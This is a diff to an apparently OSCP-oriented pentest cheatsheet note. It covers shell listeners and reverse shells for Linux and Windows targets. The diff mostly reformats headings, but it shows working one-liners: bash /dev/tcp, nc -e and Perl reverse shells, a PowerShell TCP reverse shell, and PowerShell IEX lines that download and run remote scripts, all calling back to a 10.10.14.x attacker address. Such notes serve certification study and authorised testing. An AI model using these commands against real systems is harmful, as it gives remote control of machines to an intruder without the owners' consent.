@@ -14,7 +14,7 @@ aliases:
 created: 2026-11-30
 ---
 
-# OSCP — Shells, File Transfer & Command Cheatsheet
+# Shells, File Transfer & Command Cheatsheet
 
 > [!abstract] How to use this note
 > This is the **"I have code execution, now what?"** reference — getting a shell, upgrading it, moving files on/off the box, and the handful of built-in commands you run on every host.
@@ -37,30 +37,41 @@ created: 2026-11-30
 
 ## 1. Listeners
 
+Basic netcat listener
+
 ```bash
-:: Basic netcat listener
 nc -lvnp 4444
+```
 
-:: rlwrap (Windows)
+rlwrap (Windows) - Includes features such as command history
+
+``` bash
 rlwrap nc -lvnp 4444
+```
 
-:: pwncat-cs — auto-upgrades the shell to a full TTY (Linux)
+pwncat-cs (Linux) - Upgrades to a full TTY automatically
+
+``` bash
 pwncat-cs -lp 4444
+```
 
-:: Metasploit multi/handler (Meterpreter Shell)
+Metasploit multi/handler (Meterpreter Shell)
+
+``` bash
 sudo msfconsole -q -x "use multi/handler; set payload windows/x64/meterpreter/reverse_tcp; set LHOST $LHOST; set LPORT $LPORT; run"
 ```
 
 ---
 
-## 2. Reverse shells
+## 2. Reverse Shells
 
-### 2a. Linux target
+### 2a. Linux Target
+
 ```bash
 :: Bash Shell
 bash -i >& /dev/tcp/10.10.14.x/4444 0>&1
 
-:: Bash -c wrapper — use when the injection point needs bash invoked explicitlyll
+:: Bash -c wrapper — use when the injection point needs bash invoked explicitly
 bash -c 'bash -i >& /dev/tcp/10.10.14.x/4444 0>&1'
 
 :: Bash alternate — when the above gets mangled by the shell/webapp
@@ -82,7 +93,8 @@ nc 10.10.14.x 4444 -e /bin/bash
 perl -e 'use Socket;$i="10.10.14.x";$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");'
 ```
 
-### 2b. Windows target — PowerShell
+### 2b. Windows target (PowerShell))
+
 ```powershell
 :: PowerShell reverse shell one-liner (the Nishang-style workhorse) — paste into a PS prompt or run via payload
 powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('10.10.14.x',4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
@@ -94,7 +106,7 @@ powershell -c "IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.x/p
 powershell -c "IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.x/Invoke-ConPtyShell.ps1');Invoke-ConPtyShell 10.10.14.x 4444"
 ```
 
-### 2c. Windows target — cmd / nc.exe
+### 2c. Windows target (cmd / nc.exe)
 ```batch
 :: Upload nc.exe to the target first, then call back with a cmd shell
 nc.exe 10.10.14.x 4444 -e cmd.exe
